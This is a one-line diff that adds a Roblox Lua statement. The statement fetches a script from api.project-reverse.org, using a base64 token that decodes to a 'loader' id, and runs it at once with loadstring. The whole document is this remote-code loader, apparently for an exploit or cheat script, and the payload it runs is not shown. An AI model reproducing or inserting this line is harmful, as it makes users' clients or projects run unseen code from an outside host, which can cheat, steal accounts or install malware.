@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.project-reverse.org/run/eyJpZCI6Ijg3MmQwNzJlLTc1YjQtNDM0YS1iZDU2LTYwYThiMWI0NjA0OCIsImtpbmQiOiJsb2FkZXIiLCJ2aXN1YWwiOnsiaWQiOiJ1bml2ZXJzYWwifX0"))()
